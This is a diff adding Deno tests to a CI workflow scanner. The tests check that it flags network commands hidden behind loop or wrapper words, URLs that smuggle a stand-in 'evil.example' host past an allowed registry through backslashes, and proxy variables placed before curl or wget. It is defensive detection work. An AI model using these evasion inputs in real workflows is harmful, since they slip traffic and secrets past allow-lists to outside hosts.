@@ -3864,3 +3864,140 @@ Deno.test("unclosed GitHub expressions fail closed during shell literal reads (I
     diffOf(WF, ["      - run: ./send-report notes.txt # ${{ matrix.peer"]),
   );
 });
+
+const LEADING_WORDS = [
+  "while",
+  "until",
+  "if true; then :; elif",
+  "{",
+  "timeout 30",
+  "timeout -k 5 --signal=TERM 30s",
+  "/usr/bin/timeout 30",
+  "nice",
+  "nice -n 10",
+  "nice --adjustment=10",
+  "time -p",
+  "while ! timeout 30",
+];
+
+Deno.test("a network command behind a loop, group or wrapper word is judged (Issue #6019)", () => {
+  for (const lead of LEADING_WORDS) {
+    expectFinding(
+      diffOf(WF, [`      - run: ${lead} curl -fsS "$TARGET"`]),
+      WF,
+      2,
+      "no literal host could be read",
+    );
+    // The command is also judged by its own target beside an allowed URL.
+    expectFinding(
+      diffOf(WF, [
+        `      - run: ${lead} curl "$TARGET" https://registry.npmjs.org/x`,
+      ]),
+      WF,
+      2,
+      "the target `$TARGET` of `curl`",
+    );
+  }
+});
+
+Deno.test("a loop, group or wrapper word in front of a readable or non-network command is silent (Issue #6019)", () => {
+  for (const lead of LEADING_WORDS) {
+    expectSilent(diffOf(WF, [`      - run: ${lead} ./build.sh "$TARGET"`]));
+    expectSilent(
+      diffOf(WF, [`      - run: ${lead} curl https://registry.npmjs.org/x`]),
+    );
+  }
+  // The word after the wrapper's operands is the command, not `curl` as data.
+  expectSilent(diffOf(WF, ['      - run: timeout 30 grep curl "$FILE"']));
+});
+
+Deno.test("a URL authority that continues after a backslash has no readable host (Issue #6020)", () => {
+  for (
+    const url of [
+      "https://registry.npmjs.org\\@evil.example/x",
+      '"https://registry.npmjs.org\\@evil.example/x"',
+      '"https://localhost\\@evil.example/x"',
+      '"https://registry.npmjs.org\\.evil.example/x"',
+      '"https://registry.npmjs.org\\"@evil.example/x"',
+    ]
+  ) {
+    expectFinding(
+      diffOf(WF, [`      - run: curl -fsS ${url}`]),
+      WF,
+      2,
+      "a host could not be read",
+    );
+  }
+  // Without a backslash the closing quote still ends the word's first part only.
+  expectFinding(
+    diffOf(WF, [
+      "      - run: curl -fsS 'https://registry.npmjs.org\"@evil.example/x'",
+    ]),
+    WF,
+    2,
+    "of `curl` is not an http(s) URL on a package or loopback host",
+  );
+});
+
+Deno.test("an escaped quote or path after a URL's host still ends it (Issue #6020)", () => {
+  for (
+    const run of [
+      'node -e "fetch(\\"https://registry.npmjs.org\\")"',
+      'node -e "fetch(\\"https://registry.npmjs.org\\", { from: 1 }) // a@b"',
+      "curl https://registry.npmjs.org\\/x",
+      "curl https://registry.npmjs.org\\?a=1",
+    ]
+  ) {
+    expectSilent(diffOf(WF, [`      - run: ${run}`]));
+  }
+});
+
+Deno.test("a proxy assigned in front of a network command is judged like --proxy (Issue #6021)", () => {
+  const url = "https://registry.npmjs.org/x";
+  for (
+    const run of [
+      `https_proxy=$P curl ${url}`,
+      `HTTPS_PROXY="$P" curl ${url}`,
+      `http_proxy=\${{ matrix.proxy }} wget ${url}`,
+      `ALL_PROXY=$P CI=true curl ${url}`,
+      `env all_proxy=$P curl ${url}`,
+      `https_proxy=$(cat proxy.txt) curl ${url}`,
+      `https_proxy="$(cat proxy.txt)" curl ${url}`,
+      `timeout 30 env https_proxy=$P curl ${url}`,
+      `https_proxy=proxy:3128 curl ${url}`,
+      `https_proxy=socks5://localhost:1080 curl ${url}`,
+    ]
+  ) {
+    expectFinding(
+      diffOf(WF, [`      - run: ${run}`]),
+      WF,
+      2,
+      "is not an http(s) URL on a package or loopback host",
+    );
+  }
+  const problem = scanSecretExposure(
+    diffOf(WF, [`      - run: https_proxy=$P curl ${url}`]),
+    DEFAULT_BRANCH,
+  ).findings[0]!.problem;
+  assertStringIncludes(
+    problem,
+    "the `https_proxy` value `$P` in front of `curl`",
+  );
+});
+
+Deno.test("a loopback or empty proxy and an unrelated assignment are silent (Issue #6021)", () => {
+  const url = "https://registry.npmjs.org/x";
+  for (
+    const run of [
+      `https_proxy=http://localhost:3128 curl ${url}`,
+      `HTTPS_PROXY="http://127.0.0.1:3128" curl ${url}`,
+      `https_proxy= curl ${url}`,
+      `CI=true curl ${url}`,
+      `no_proxy=$HOSTS curl ${url}`,
+      `https_proxy=$P ./build.sh`,
+      `https_proxy=$P ./build.sh; curl ${url}`,
+    ]
+  ) {
+    expectSilent(diffOf(WF, [`      - run: ${run}`]));
+  }
+});
